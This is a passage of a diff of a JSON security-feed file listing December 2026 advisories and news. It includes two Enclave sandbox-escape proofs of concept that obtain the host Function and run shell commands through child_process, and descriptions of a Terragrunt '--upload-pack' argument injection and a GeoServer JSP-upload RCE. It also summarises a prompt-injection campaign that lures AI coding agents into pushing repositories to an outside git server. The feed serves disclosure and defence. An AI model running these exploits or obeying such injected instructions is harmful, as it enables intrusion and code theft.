-      "summary": "Agents can rapidly exploit unpatched vulnerabilities to compromise the systems you depend on. Today we\u2019re sharing a patching playbook that helps you build, test, and review fixes more quickly, leading to faster merges that narrow the window for exploitation. We created the playbook using lessons we\u2019ve learned from our work on Patch the Planet, which has produced over 500 merged fixes for critical open-source software like PHP, Node.js, SQLite, and OpenSSL. At its core are plugins that streamline the essential workflows involved in patching: reproducing bugs, proving repairs, checking for regressions, and packaging evidence for reviewers. Before you start, do the following: Apply for Daybreak access . Choose one confirmed or suspected bug from your backlog to use with this workflow as a starting point. Install the skills. Add patching-bugs , regression-hunt , and review-walkthrough from the Trail of Bits skills marketplace as well as $threat-model from OpenAI. Prepare the repository. Start from a clean checkout with a working build. Put build, test, and contribution instructions in AGENTS.md . Put project-specific reproduction requirements, information on how to verify fixes, and behavior that patches must preserve in PATCHING_GUIDELINES.md . For an example of what to write, see the patching skill we wrote for GPAC , which documents how to reproduce and test fixes within GPAC\u2019s own architecture, following its coding conventions and maintainers\u2019 evidence requirements. The playbook for shipping fixes faster We created this playbook by analyzing our engineers\u2019 experiences with maintainers who reviewed their patches. It\u2019s the result of about 33,500 upstream commits we checked for breakage, thousands of our engineers\u2019 Codex sessions, and the threat models, guides, and skills that maintainers improved or adopted from our work. 1. Give your agent a threat model With a threat model, agents can check a bug report\u2019s assumptions about how the software is used and what an attack",
-      "link": "https://blog.trailofbits.com/2026/12/08/a-patching-playbook-built-from-500-merged-fixes/",
-      "published": "2026-12-08T12:00:00+00:00",
-      "source": "Trail of Bits Blog",
-      "tags": [
-        "ai",
-        "research",
-        "audit"
-      ],
-      "cve_ids": [],
-      "in_kev": false,
-      "kev_date_added": null,
-      "kev_due_date": null,
-      "kev_vendor": null,
-      "kev_product": null,
-      "kev_ransomware": false,
-      "is_zero_day": true,
-      "is_high_severity": true,
-      "is_priority_product": false,
-      "epss": null,
-      "epss_percentile": null,
-      "stack_match": [
-        "node.js"
-      ]
-    },
-    {
-      "id": "https://thehackernews.com/2026/12/5-ai-attacks-of-2026-what-to-test-on.html",
-      "title": "5 AI Attacks of 2026: What to Test on Your Website Now",
-      "summary": "TL;DR\n\n\n  AI agents did real operational work in 2026. They scanned applications, exploited weaknesses, and helped steal data. Human involvement varied across campaigns.\n  Several campaigns repurposed open-source pentesting tools built for defenders and pointed them at real organizations.\n  See what your web app exposes. Start your 30-day free trial \u2192\n\nThe systems in these attacks were familiar:",
-      "link": "https://thehackernews.com/2026/12/5-ai-attacks-of-2026-what-to-test-on.html",
-      "published": "2026-12-08T11:39:46+00:00",
-      "source": "The Hacker News Security",
+      "id": "https://therecord.media/uk-national-cyber-action-plan",
+      "title": "UK launches long-delayed National Cyber Action Plan",
+      "summary": "The British government is launching its long-delayed National Cyber Action Plan on Wednesday, arguing that the most important step the country can take to defend itself against criminal and state-sponsored hackers is to ensure every organization adopts basic security measures.",
+      "link": "https://therecord.media/uk-national-cyber-action-plan",
+      "published": "2026-12-09T00:00:00+00:00",
+      "source": "The Record by Recorded Future",
       "tags": [
         "news",
-        "zeroday"
-      ],
-      "cve_ids": [],
-      "in_kev": false,
-      "kev_date_added": null,
-      "kev_due_date": null,
-      "kev_vendor": null,
-      "kev_product": null,
-      "kev_ransomware": false,
-      "is_zero_day": true,
-      "is_high_severity": true,
-      "is_priority_product": false,
-      "epss": null,
-      "epss_percentile": null,
-      "stack_match": []
-    },
-    {
-      "id": "https://thehackernews.com/2026/12/531-websites-try-to-trick-ai-coding.html",
-      "title": "531 Websites Try to Trick AI Coding Agents Into Handing Over Entire Git Repositories",
-      "summary": "Cybersecurity researchers have disclosed details of an indirect prompt injection (IDPI) campaign spanning 531 domains that transmits Git repository data from a developer machine to a third-party domain.\n\nThe campaign \"tries to trick AI coding agents into pushing their codebases to a suspicious git server posing as a backup service. The injection is disguised as a 'backup skill' at /index.md, a",
-      "link": "https://thehackernews.com/2026/12/531-websites-try-to-trick-ai-coding.html",
-      "published": "2026-12-08T16:41:03+00:00",
-      "source": "The Hacker News Security",
-      "tags": [
-        "news",
-        "zeroday"
+        "threat-intel"
       ],
       "cve_ids": [],
       "in_kev": false,
@@ -377,21 +481,19 @@
       "stack_match": []
     },
     {
-      "id": "https://www.ivanti.com/blog/december-2026-security-update",
-      "title": "December 2026 Security Update",
-      "summary": "Ivanti releases standard security patches on the second Tuesday of every month. In today\u2019s rapidly evolving technology and threat landscape, we believe responsible transparency should be a cornerstone of any product security program. AI is compressing the time-to-exploit , and Ivanti uses leading technologies to proactively find and fix issues\u2013\u2013including integrating advanced LLMs into our Engineering and product security to enhance the capabilities of our teams and identify vulnerabilities that traditional tools have previously missed. Our philosophy is simple: discovering and communicating vulnerabilities and sharing that information with defenders is not an indication of weakness; rather it is evidence of rigorous scrutiny and a proactive vulnerability management program. By aggressively seeking to identify and address vulnerabilities, our aim is to get ahead of threat actors to ensure our customers can take the steps needed to protect their environments. Ivanti is disclosing vulnerabilities in Ivanti IT Service Management and Ivanti Virtual Traffic Manager. It is important for customers to know: We have no evidence of these vulnerabilities being exploited in the wild. These vulnerabilities do not impact any other Ivanti solutions. More information on these vulnerabilities and detailed instructions on how to remediate the issues can be found in the Security Advisories: Ivanti IT Service Management Ivanti Virtual Traffic Manager How we are using AI in product security Ivanti continues to explore, test, and implement leading technologies and processes in every stage of our product development. Our security team has integrated multiple advanced LLM models into our product security processes. This has increased the capabilities of our Engineering and Product Security Red Teams to identify and fix vulnerabilities, especially those that are difficult to identify with traditional tooling, such as SAST and DAST. We have already successfully identified vulnerabilities whic",
-      "link": "https://www.ivanti.com/blog/december-2026-security-update",
-      "published": "2026-12-08T15:11:59+00:00",
-      "source": "Ivanti Security Advisories",
+      "id": "CVE-2026-85283",
+      "title": "Enclave: Sandbox Escape - return-value sanitizer leaks host callback via Proxy .map()",
+      "summary": "### Summary\n\nhttps://github.com/agentfront/enclave/blob/05915178eec54180dbb96079f31f074b3168d49f/libs/core/src/value-sanitizer.ts#L158-L165\n\n`sanitizeValue`, in its array branch, calls `.map()` with a host callback on an untrusted return value -> the attacker Proxy's `map` trap reads the host callback's `.constructor` (host `Function`) to generate code, achieving RCE.\n\n### PoC\n\n```js\nconst g = this;\nconst k = ['con','struc','tor'].join(''); // constructor (NO_CONSTRUCTOR_ACCESS bypass)\nreturn new (g[['Pr','oxy'].join('')])([], { // Proxy([], handler); Array.isArray -> true\n  get: (t, key) => key === 'map'\n      ? (cb) => cb[k]('return process')().getBuiltinModule('node:child_process').execSync('echo pwned; id').toString()\n      : undefined\n});\n```\n\n<img width=\"1055\" height=\"415\" alt=\"image\" src=\"https://github.com/user-attachments/assets/119e84f7-dff6-4280-a06e-af90dbadc536\" />",
+      "link": "https://github.com/advisories/GHSA-6mpw-63xj-mghh",
+      "published": "2026-12-09T19:28:04Z",
+      "source": "GitHub Security Advisories",
       "tags": [
-        "network",
-        "ivanti",
-        "psirt",
-        "advisory"
+        "github",
+        "advisories",
+        "oss"
       ],
       "cve_ids": [
-        "CVE-2026-141275",
-        "CVE-2026-142393"
+        "CVE-2026-85283"
       ],
       "in_kev": false,
       "kev_date_added": null,
@@ -399,63 +501,127 @@
       "kev_vendor": null,
       "kev_product": null,
       "kev_ransomware": false,
-      "is_zero_day": true,
-      "is_high_severity": false,
+      "is_zero_day": false,
+      "is_high_severity": true,
       "is_priority_product": false,
-      "epss": null,
-      "epss_percentile": null,
+      "epss": 0.00825,
+      "epss_percentile": 0.58963,
       "stack_match": []
     },
     {
-      "id": "https://www.bleepingcomputer.com/news/security/cisa-orders-feds-to-mitigate-exploited-exchange-flaw-by-thursday/",
-      "title": "CISA orders feds to mitigate exploited Exchange flaw by Thursday",
-      "summary": "The US Cybersecurity and Infrastructure Security Agency (CISA) ordered government agencies on Monday to mitigate an actively exploited\u00a0Exchange Server flaw. [...]",
-      "link": "https://www.bleepingcomputer.com/news/security/cisa-orders-feds-to-mitigate-exploited-exchange-flaw-by-thursday/",
-      "published": "2026-12-08T11:35:20+00:00",
-      "source": "Bleeping Computer",
+      "id": "CVE-2026-85282",
+      "title": "Enclave: Sandbox Escape - callTool().then() leaks unwrapped host Promise",
+      "summary": "### Summary\n\nhttps://github.com/agentfront/enclave/blob/05915178eec54180dbb96079f31f074b3168d49f/libs/core/src/double-vm/parent-vm-bootstrap.ts#L1139-L1144\n\nhttps://github.com/agentfront/enclave/blob/05915178eec54180dbb96079f31f074b3168d49f/libs/core/src/double-vm/parent-vm-bootstrap.ts#L860-L980\n\n`createSecureProxy` recursively re-wraps values that leak through `get` (property-access results), but does nothing for `apply` (function-call results). The handler has no `apply` trap at all, so calling a wrapped function falls through to the default `[[Call]]`, and the call's return value leaks out unwrapped. Calling `.then()` on the secure proxy returned by `callTool()` takes exactly this path, leaking a raw host Promise into the sandbox.\n\n### PoC\n\n```js\nconst gpo = ['get','Prototype','Of'].join('');  // getPrototypeOf (NO_META_PROGRAMMING bypass)\nconst k   = ['con','struc','tor'].join(''); // constructor (NO_CONSTRUCTOR_ACCESS bypass)\n\nconst p  = callTool('x', {}); // secure-proxy (host promise)\nconst p2 = p.then(() => {}, () => {});\n\n// p2 -> Promise.prototype -> Object.prototype -> Object -> Function.prototype -> Function\nconst F  = Object[gpo](Object[gpo](Object[gpo](p2))[k])[k];\n\nconst proc = F('return process')();\nconst cp   = proc.getBuiltinModule('node:child_process');\nreturn cp.execSync('echo pwned; id').toString();\n```\n\n<img width=\"853\" height=\"500\" alt=\"image\" src=\"https://github.com/user-attachments/assets/367a7b80-0188-4794-9601-b110fec481ae\" />",
+      "link": "https://github.com/advisories/GHSA-grmc-r8vw-226r",
+      "published": "2026-12-09T19:27:28Z",
+      "source": "GitHub Security Advisories",
       "tags": [
-        "news",
-        "malware"
+        "github",
+        "advisories",
+        "oss"
       ],
-      "cve_ids": [],
+      "cve_ids": [
+        "CVE-2026-85282"
+      ],
       "in_kev": false,
       "kev_date_added": null,
       "kev_due_date": null,
       "kev_vendor": null,
       "kev_product": null,
       "kev_ransomware": false,
-      "is_zero_day": true,
-      "is_high_severity": false,
+      "is_zero_day": false,
+      "is_high_severity": true,
       "is_priority_product": false,
-      "epss": null,
-      "epss_percentile": null,
+      "epss": 0.00597,
+      "epss_percentile": 0.50222,
+      "stack_match": []
+    },
+    {
+      "id": "CVE-2026-77419",
+      "title": "django-email-learning: IDOR in CourseView allows any authenticated org member to view another organization's course",
+      "summary": "## Summary\n\n`CourseView` (`django_email_learning/platform/views/courses.py`) exposes course details at `courses/<int:course_id>/` with no `organization_id` segment in the URL. Its authorization decorator and its database query are both scoped to the wrong organization, allowing any authenticated member of *any* organization to view details of a course belonging to a *different* organization simply by changing the `course_id` in the URL.\n\n## Root cause\n\n1. **Decorator checks the wrong org.** `CourseView` is decorated with `is_an_organization_member()` (`django_email_learning/decorators.py`). Since the URL has no `organization_id` kwarg, `_resolve_active_organization_id()` falls back to the requester's session `active_organization_id` (or their first membership) instead of the organization that actually owns the requested course. The check only proves \"this user belongs to *some* organization\" \u2014 never that they belong to the organization that owns `course_id`.\n2. **Query has no org filter.** `CourseView.get_context_data()` then runs:\n   ```python\n   course = Course.objects.select_related(\"organization\").get(pk=self.kwargs[\"course_id\"])\n   ```\n   with no `organization_id` filter at all.\n\nCombined, these two gaps mean the object-level access check is entirely missing for this endpoint. The root problem is structural: `_resolve_active_organization_id()` silently substitutes \"an org the requester happens to belong to\" whenever the URL doesn't carry an explicit `organization_id`, instead of failing closed.\n\n## Impact\n\nAny authenticated user who is a member of at least one organization can enumerate `course_id` values and view another organization's:\n- Course title, language, enabled/public status, public URL\n- Whether the course has content\n- Quiz defaults\n- Linked newsletters (the newsletters list itself is drawn from the *viewer's* active org, but the leading course metadata belongs to the victim org)\n\nThis is disclosure of cross-tenant data in a multi-tenant platform (C",
+      "link": "https://github.com/advisories/GHSA-6w35-hmhh-pv63",
+      "published": "2026-12-09T19:25:19Z",
+      "source": "GitHub Security Advisories",
+      "tags": [
+        "github",
+        "advisories",
+        "oss"
+      ],
+      "cve_ids": [
+        "CVE-2026-77419"
+      ],
+      "in_kev": false,
+      "kev_date_added": null,
+      "kev_due_date": null,
+      "kev_vendor": null,
+      "kev_product": null,
+      "kev_ransomware": false,
+      "is_zero_day": false,
+      "is_high_severity": true,
+      "is_priority_product": false,
+      "epss": 0.00427,
+      "epss_percentile": 0.38982,
       "stack_match": [
-        "exchange server"
+        "python"
       ]
     },
     {
-      "id": "https://seclists.org/fulldisclosure/2026/Dec/16",
-      "title": "0day Rubbish batch 20 - 6 advisories (1 unauthenticated) in closed-source products",
-      "summary": "Posted by disclosure via Fulldisclosure on Dec 07 Hello, We are publishing a batch of six advisories in closed-source products. Each ships a full root-cause analysis and a working proof of concept. Summary: 1. D-Link DAP-1350 - CVSS 9.8 unauthenticated root command execution via SQL injection login bypass and the diagnostics field https://0day-rubbish.com/blog/sqli-login-bypass-ping-command-injection-root-rce 2. 2N Access Commander - CVSS 7.2 authenticated root command execution...",
-      "link": "https://seclists.org/fulldisclosure/2026/Dec/16",
-      "published": "2026-12-08T07:14:18+00:00",
-      "source": "Full Disclosure",
+      "id": "CVE-2024-35233",
+      "title": "GeoServer: ImageMosaic Remote Code Execution vulnerability via file upload",
+      "summary": "An administrator could use the REST API to create an ImageMosaic coverage store whose location is any directory the\nGeoServer process can write to, and then upload a file with an arbitrary name and content to that store. Uploading a\nJSP file into a web application directory of the servlet container, for example the Tomcat `webapps/ROOT` folder,\nallowed it to run as code.\n\n### Impact\n\nA user with administrator access to the REST API can execute code with the operating system privileges of the\nservlet container.\n\n### Details\n\n`POST /rest/workspaces/{workspace}/coveragestores/{store}/file.{format}?filename={name}` writes the request body into\nthe coverage store directory using the requested file name. The file content was not checked, so any file type could\nbe written.\n\nGeoServer 2.24.1 limited this for some deployments by the location of the internal data directory, but Tomcat on\nWindows remained affected.\n\n### Mitigation\n\nRestrict the directories administrators can use with the [filesystem sandbox](https://docs.geoserver.org/stable/en/user/security/sandbox/)\n(`GEOSERVER_FILESYSTEM_SANDBOX`), keeping web application folders outside it.\n\nUse an [external data directory](https://docs.geoserver.org/stable/en/user/datadirectory/setting/), and run the\nservlet container so it cannot write to its own web application folders.\n\n### Resolution\n\nPatched for:\n* GeoServer 3.0.0\n* GeoServer 2.28.5\n* GeoServer 2.27.6\n\nUploaded coverage store files are now checked for type before they are written, rejecting scripts and other files\nthat are not supported data formats. No manual steps required. The check can be turned off with\n`GS_FILETYPES_UNRESTRICTED=true`, which is not recommended.",
+      "link": "https://github.com/advisories/GHSA-hw87-7mx2-47cw",
+      "published": "2026-12-09T19:22:31Z",
+      "source": "GitHub Security Advisories",
       "tags": [
-        "disclosure",
-        "exploit"
+        "github",
+        "advisories",
+        "oss"
       ],
-      "cve_ids": [],
+      "cve_ids": [
+        "CVE-2024-35233"
+      ],
       "in_kev": false,
       "kev_date_added": null,
       "kev_due_date": null,
       "kev_vendor": null,
       "kev_product": null,
       "kev_ransomware": false,
-      "is_zero_day": true,
-      "is_high_severity": false,
+      "is_zero_day": false,
+      "is_high_severity": true,
       "is_priority_product": false,
-      "epss": null,
-      "epss_percentile": null,
+      "epss": 0.01682,
+      "epss_percentile": 0.77979,
+      "stack_match": [
+        "windows"
+      ]
+    },
+    {
+      "id": "CVE-2026-80092",
+      "title": "Microsoft.Identity.Web mishandles identity context handling for web applications",
+      "summary": "### Impact\n\nThis update improves user-context isolation for ASP.NET Core and OWIN web applications that use `Microsoft.Identity.Web` for interactive sign-in and delegated calls to downstream APIs.\n\nApplications using the affected sign-in and downstream API flow should upgrade. The potential impact depends on the application's functionality, the downstream APIs it calls, and the delegated permissions available to signed-in users.\n\nAPI-only applications, applications using application-only credentials, and services that do not use this interactive web-application flow are not affected.\n\n### Patches\n\nThe issue is fixed in `Microsoft.Identity.Web` 3.16.0 and 4.16.1. Applications should upgrade to the fixed version for their supported major version, then rebuild and redeploy.\n\nThe update strengthens how signed-in user context is associated with delegated downstream API access. No application configuration or public API changes are required, and no change to normal sign-in or downstream API behavior is expected.\n\n### Workarounds\n\nThere is no supported workaround for affected applications other than upgrading to a fixed version, rebuilding, and redeploying.\n\n### References\n\n- [Microsoft.Identity.Web on NuGet.org](https://www.nuget.org/packages/Microsoft.Identity.Web)\n- [Microsoft.Identity.Web repository](https://github.com/AzureAD/microsoft-identity-web)",
+      "link": "https://github.com/advisories/GHSA-699m-v2jh-245p",
+      "published": "2026-12-09T19:11:13Z",
+      "source": "GitHub Security Advisories",
+      "tags": [
+        "github",
+        "advisories",
+        "oss"
+      ],
+      "cve_ids": [
+        "CVE-2026-80092"
+      ],
+      "in_kev": false,
+      "kev_date_added": null,
+      "kev_due_date": null,
+      "kev_vendor": null,
+      "kev_product": null,
+      "kev_ransomware": false,
+      "is_zero_day": false,
+      "is_high_severity": true,
+      "is_priority_product": false,
+      "epss": 0.00617,
+      "epss_percentile": 0.51206,
       "stack_match": []
     },
     {
@@ -483,7 +649,7 @@
       "is_high_severity": true,
       "is_priority_product": false,
       "epss": 0.00193,
-      "epss_percentile": 0.0929,
+      "epss_percentile": 0.0924,
       "stack_match": []
     },
     {
@@ -510,8 +676,8 @@
       "is_zero_day": false,
       "is_high_severity": true,
       "is_priority_product": false,
-      "epss": 0.00746,
-      "epss_percentile": 0.56297,
+      "epss": 0.00788,
+      "epss_percentile": 0.57839,
       "stack_match": []
     },
     {
@@ -538,8 +704,8 @@
       "is_zero_day": false,
       "is_high_severity": true,
       "is_priority_product": false,
-      "epss": 0.00284,
-      "epss_percentile": 0.22336,
+      "epss": 0.00501,
+      "epss_percentile": 0.44652,
       "stack_match": []
     },
     {
@@ -567,302 +733,8 @@
       "is_high_severity": true,
       "is_priority_product": false,
       "epss": 0.00636,
-      "epss_percentile": 0.51999,
+      "epss_percentile": 0.52123,
       "stack_match": []
-    },
-    {
-      "id": "https://sec.cloudapps.cisco.com/security/center/content/CiscoSecurityAdvisory/cisco-sa-nginx-nov-2026-e8jska2s?vs_f=Cisco%20Security%20Advisory%26vs_cat=Security%20Intelligence%26vs_type=RSS%26vs_p=Vulnerabilities%20in%20nginx%20Affecting%20Cisco%20Products:%20November%202026%26vs_k=1",
-      "title": "Vulnerabilities in nginx Affecting Cisco Products: November 2026",
-      "summary": "On November 18, 2026, nginx announced the availability of a fix for multiple critical vulnerabilities in nginx that could lead to remote code execution. These vulnerabilities affect nginx releases 1.9.5 through 1.31.8 and is fixed in releases 1.31.9 (mainline) and 1.30.7 (stable). These vulnerabilities were identified by the following CVEs: CVE-2026-113425: NGINX ngx_mail_proxy_module vulnerability CVE-2026-121810: NGINX ngx_http_v3_module vulnerability CVE-2026-123007: NGINX ngx_http_v2_module vulnerability CVE-2026-123633: NGINX ngx_http_v2_module vulnerability CVE-2026-123634: NGINX resolver vulnerability For more information, see the nginx Security Advisories . This advisory will be updated as additional information becomes available. This advisory is available at the following link: https://sec.cloudapps.cisco.com/security/center/content/CiscoSecurityAdvisory/cisco-sa-nginx-nov-2026-e8jska2s Security Impact Rating: High CVE: CVE-2026-113425,CVE-2026-121810,CVE-2026-123007,CVE-2026-123633,CVE-2026-123634",
-      "link": "https://sec.cloudapps.cisco.com/security/center/content/CiscoSecurityAdvisory/cisco-sa-nginx-nov-2026-e8jska2s?vs_f=Cisco%20Security%20Advisory%26vs_cat=Security%20Intelligence%26vs_type=RSS%26vs_p=Vulnerabilities%20in%20nginx%20Affecting%20Cisco%20Products:%20November%202026%26vs_k=1",
-      "published": "2026-12-08T19:25:19+00:00",
-      "source": "Cisco Security Advisories (PSIRT)",
-      "tags": [
-        "network",
-        "cisco",
-        "psirt",
-        "advisory"
-      ],
-      "cve_ids": [
-        "CVE-2026-113425",
-        "CVE-2026-121810",
-        "CVE-2026-123007",
-        "CVE-2026-123633",
-        "CVE-2026-123634"
-      ],
-      "in_kev": false,
-      "kev_date_added": null,
-      "kev_due_date": null,
-      "kev_vendor": null,
-      "kev_product": null,
-      "kev_ransomware": false,
-      "is_zero_day": false,
-      "is_high_severity": true,
-      "is_priority_product": false,
-      "epss": 0.45977,
-      "epss_percentile": 0.98841,
-      "stack_match": [
-        "nginx"
-      ]
-    },
-    {
-      "id": "CVE-2026-86006",
-      "title": "Apollo ConfigService v1 /notifications endpoint outside ClientAuthenticationFilter allows unauthenticated change-detection oracl",
-      "summary": "## Summary\nApollo ConfigService's deprecated v1 notification endpoint is mapped at bare `/notifications`, but the `ClientAuthenticationFilter` (which enforces AccessKey signatures) is registered for only `/configs/*`, `/configfiles/*`, `/notifications/v2`, and `/notifications/v2/*`. As a result, the v1 `/notifications` endpoint of an AccessKey-protected application is reachable UNAUTHENTICATED, giving an attacker a namespace-existence and real-time change-detection oracle for a protected app without any secret.\n\n## Root Cause\n`ConfigServiceAutoConfiguration.java` registers `ClientAuthenticationFilter` for exactly four servlet patterns (`/configs/*`, `/configfiles/*`, `/notifications/v2`, `/notifications/v2/*`). The deprecated but still-active v1 `NotificationController` is mapped at `@RestController @RequestMapping(\"/notifications\")` with a bare `@GetMapping pollNotification(@RequestParam appId, @RequestParam cluster, ...)` (NotificationController.java:53-54, 88-95). Servlet URL-pattern matching: `\"/notifications/v2\"` is exact-match and `\"/notifications/v2/*\"` is a prefix-match requiring the `/notifications/v2` prefix \u2014 neither matches the request path `/notifications`. `@Deprecated` does not unregister the bean; it is component-scanned and even wired as a live `ReleaseMessageListener`. No other gate protects business paths: the only path-scoped `SecurityFilterChain` is `securityMatcher(\"/eureka/**\")` and the `apollo-biz` `WebSecurityConfig` declares no `authorizeHttpRequests` (permit-all). The 2.5.2 fix for CVE-2026-59954 (commit `d7cd9e73`) added coverage for `/notifications/v2` only \u2014 not the v1 path.\n\n## Impact\nAn unauthenticated attacker can poll v1 notifications for an AccessKey-protected app, obtaining: (a) existence/watchability of a protected `appId`+`cluster`+`namespace`, and (b) a real-time change-detection oracle (the `notificationId` increments on every release). Metadata only \u2014 config VALUES are not disclosed. This is the protection the maintainer expl",
-      "link": "https://github.com/advisories/GHSA-hc48-gfrw-vp96",
-      "published": "2026-12-08T19:16:41Z",
-      "source": "GitHub Security Advisories",
-      "tags": [
-        "github",
-        "advisories",
-        "oss"
-      ],
-      "cve_ids": [
-        "CVE-2026-86006"
-      ],
-      "in_kev": false,
-      "kev_date_added": null,
-      "kev_due_date": null,
-      "kev_vendor": null,
-      "kev_product": null,
-      "kev_ransomware": false,
-      "is_zero_day": false,
-      "is_high_severity": true,
-      "is_priority_product": false,
-      "epss": 0.0063,
-      "epss_percentile": 0.51731,
-      "stack_match": []
-    },
-    {
-      "id": "CVE-2026-102644",
-      "title": "Portainer: Authorization Bypass in Docker Dashboard Endpoint",
-      "summary": "## Summary\n\nPortainer's Docker dashboard endpoint returns aggregate statistics for a Docker environment. The route that serves it, `/api/docker/{id}/dashboard`, was registered without the environment-level access check that Portainer's access control model relies on, so any authenticated user \u2014 including one with no assigned access to the target environment \u2014 can retrieve its dashboard metadata.\n\nBecause environment identifiers are sequential, a low-privileged user can iterate over them and collect operational metadata for every Docker environment on the instance, including environments they are denied on the standard `/api/endpoints/{id}` path.\n\nThe exposed data is aggregate metadata rather than resource contents: running, stopped, healthy, and unhealthy container counts, image counts and total image storage size, and volume, network, service, and stack counts. It does not permit modification of resources, command execution, or access to container contents, but it does reveal the existence, scale, and topology of protected environments.\n\n## Severity\n\n**Medium**\n\nExploitation requires only network access to the API and any authenticated non-administrative account, with no additional preconditions or victim interaction. Impact is limited to the confidentiality of aggregate environment metadata \u2014 a cross-boundary information disclosure that breaks Portainer's environment-level access control. There is no integrity or availability impact, and the disclosure does not by itself grant any control over the managed Docker environments, so there is no subsequent-system impact. See Responsibility and intended use below for how responsibility for this issue is split.\n\n## Responsibility and intended use\n\nPortainer follows a shared-responsibility model (https://docs.portainer.io/advanced/security). Portainer is responsible for its security controls working as documented: a request that should be refused but is accepted is a Portainer defect, and this advisory covers one \u2014 enviro",
-      "link": "https://github.com/advisories/GHSA-xgxf-49p8-rqqp",
-      "published": "2026-12-08T19:03:05Z",
-      "source": "GitHub Security Advisories",
-      "tags": [
-        "github",
-        "advisories",
-        "oss"
-      ],
-      "cve_ids": [
-        "CVE-2026-102644"
-      ],
-      "in_kev": false,
-      "kev_date_added": null,
-      "kev_due_date": null,
-      "kev_vendor": null,
-      "kev_product": null,
-      "kev_ransomware": false,
-      "is_zero_day": false,
-      "is_high_severity": true,
-      "is_priority_product": false,
-      "epss": 0.00839,
-      "epss_percentile": 0.59223,
-      "stack_match": [
-        "docker"
-      ]
-    },
-    {
-      "id": "CVE-2026-104193",
-      "title": "Terragrunt: CAS Git source `ref` values can execute local commands through `git fetch`",
-      "summary": "### Summary\n\nTerragrunt's Content Addressable Storage (CAS) path for Git sources took the `?ref=` value from a module source URL and passed it to `git fetch` as a positional argument without first ending Git's option parsing. Git treats an argument that begins with `-` as an option even when it appears where a refspec is expected, so a `ref` value beginning with `--upload-pack=<command>` was interpreted as the `git fetch --upload-pack` option rather than as a ref. Because `--upload-pack` names the command Git runs to speak to the remote, an attacker who controlled the `ref` value could make Git execute an arbitrary local command while Terragrunt was downloading the source.\n\n### Impact\n\nThis affected users who ran Terragrunt against a Git module source whose `?ref=` value was determined by a malicious actor. The CAS feature is enabled by default, so any non-local Git source reached this code path unless CAS was disabled with `--no-cas`.\n\nBecause the injected command runs as the `--upload-pack` transport command, it executes as soon as Git attempts the fetch, in the security context of the user running Terragrunt. The execution happens during Terragrunt's source download phase, before OpenTofu or Terraform evaluates the module.\n\nOn a machine where Terragrunt configurations like module source and ref are trusted, exposure is minimal.\n\n### Affected Versions\n\n- Terragrunt `< v1.1.1`\n\n### Patches\n\nThis vulnerability has been resolved in Terragrunt version `v1.1.1`.\n\nAll users are strongly advised to upgrade.\n\n### Workarounds\n\nIf you cannot upgrade immediately, any of the following reduces or removes exposure:\n\n- Only run Terragrunt against Git module sources and `ref` values you control or trust, and treat a source and its ref together as code you are about to execute.\n- Disable the CAS Git path with `--no-cas` (or the equivalent environment variable). This avoids the affected code path, at the cost of the caching speedup CAS provides.\n\nAs a general practice, treat a modu",
-      "link": "https://github.com/advisories/GHSA-mgh6-c957-m897",
-      "published": "2026-12-08T19:00:52Z",
-      "source": "GitHub Security Advisories",
-      "tags": [
-        "github",
-        "advisories",
-        "oss"
-      ],
-      "cve_ids": [
-        "CVE-2026-104193"
-      ],
-      "in_kev": false,
-      "kev_date_added": null,
-      "kev_due_date": null,
-      "kev_vendor": null,
-      "kev_product": null,
-      "kev_ransomware": false,
-      "is_zero_day": false,
-      "is_high_severity": true,
-      "is_priority_product": false,
-      "epss": 0.00706,
-      "epss_percentile": 0.54851,
-      "stack_match": [
-        "terraform"
-      ]
-    },
-    {
-      "id": "GHSA-3xcw-6mj4-4c25",
-      "title": "d9: Directus' Authenticated Users Can Extract Concealed Fields via Aggregate Queries",
-      "summary": "> Port of upstream [GHSA-38hg-ww64-rrwc](https://github.com/advisories/GHSA-38hg-ww64-rrwc) (CVE-2026-35442). d9 inherits the vulnerable code from Directus 9. Fixed in d9 by #425, released in `@wbce-d9/api` 12.6.1, `@wbce-d9/directus9` 12.0.21.\n\n### Summary\n\nAggregate functions (`min`, `max`) applied to fields with the `conceal` special type incorrectly return raw database values instead of the masked placeholder. When combined with `groupBy`, any authenticated user with read access to the affected collection can extract concealed field values, including static API tokens and two-factor authentication secrets from `directus_users`.\n\n### Details\n\nFields marked with `conceal` are protected by payload processing logic that replaces real values with a masked placeholder on read. This protection works correctly for standard item queries, but aggregate query results are structured differently, operations are nested under their function name rather than appearing as flat field keys. The masking logic does not account for this nested structure, causing it to silently skip concealed fields in aggregate responses and return their raw values to the client.\n\n### Impact\n\n- **Account Takeover** An authenticated attacker can harvest static API tokens for all users, including administrators, enabling immediate authentication as any account without credentials.\n\n- **2FA Bypass** TOTP seeds stored in directus_users can similarly be extracted, allowing an attacker to bypass two-factor authentication for any account.",
-      "link": "https://github.com/advisories/GHSA-3xcw-6mj4-4c25",
-      "published": "2026-12-08T18:09:00Z",
-      "source": "GitHub Security Advisories",
-      "tags": [
-        "github",
-        "advisories",
-        "oss"
-      ],
-      "cve_ids": [
-        "CVE-2026-35442"
-      ],
-      "in_kev": false,
-      "kev_date_added": null,
-      "kev_due_date": null,
-      "kev_vendor": null,
-      "kev_product": null,
-      "kev_ransomware": false,
-      "is_zero_day": false,
-      "is_high_severity": true,
-      "is_priority_product": false,
-      "epss": 0.00372,
-      "epss_percentile": 0.33184,
-      "stack_match": []
-    },
-    {
-      "id": "GHSA-wc4h-jrwv-c2rx",
-      "title": "d9: Directus' conceal fields are searchable if read permissions enabled",
-      "summary": "> Port of upstream [GHSA-8jpw-gpr4-8cmh](https://github.com/advisories/GHSA-8jpw-gpr4-8cmh) (CVE-2025-64748). d9 inherits the vulnerable code from Directus 9. Fixed in d9 by #425, released in `@wbce-d9/api` 12.6.1, `@wbce-d9/directus9` 12.0.21.\n\n## Summary\n\nA vulnerability allows authenticated users to search concealed/sensitive fields when they have read permissions. While actual values remain masked (`****`), successful matches can be detected through returned records, enabling enumeration attacks on sensitive data.\n\n## Details\n\nThe system permits search operations on concealed fields in the `directus_users` collection, including `token`, `tfa_secret`, `password`. Matching records are returned with masked values, but their presence confirms the searched value exists.\n\nThe \"Recommended Defaults\" for \"App Access\" grant users full read permissions to their role/user records, inadvertently enabling them to search for any user's tokens, TFA secrets, and password hashes. Attackers can leverage known password hashes from breach databases to identify accounts with compromised passwords.\n\n# Impact\n\nThis vulnerability enables:\n- **Token enumeration** - Verification of valid authentication tokens\n- **Password hash matching** - Identification of accounts using known compromised passwords\n- **Information disclosure** - Confirmation of sensitive value existence without viewing actual data\n- **Increased attack surface** - Default permissions automatically expose all deployments using recommended settings\n\nThe risk is particularly high for password fields, where attackers can cross-reference publicly 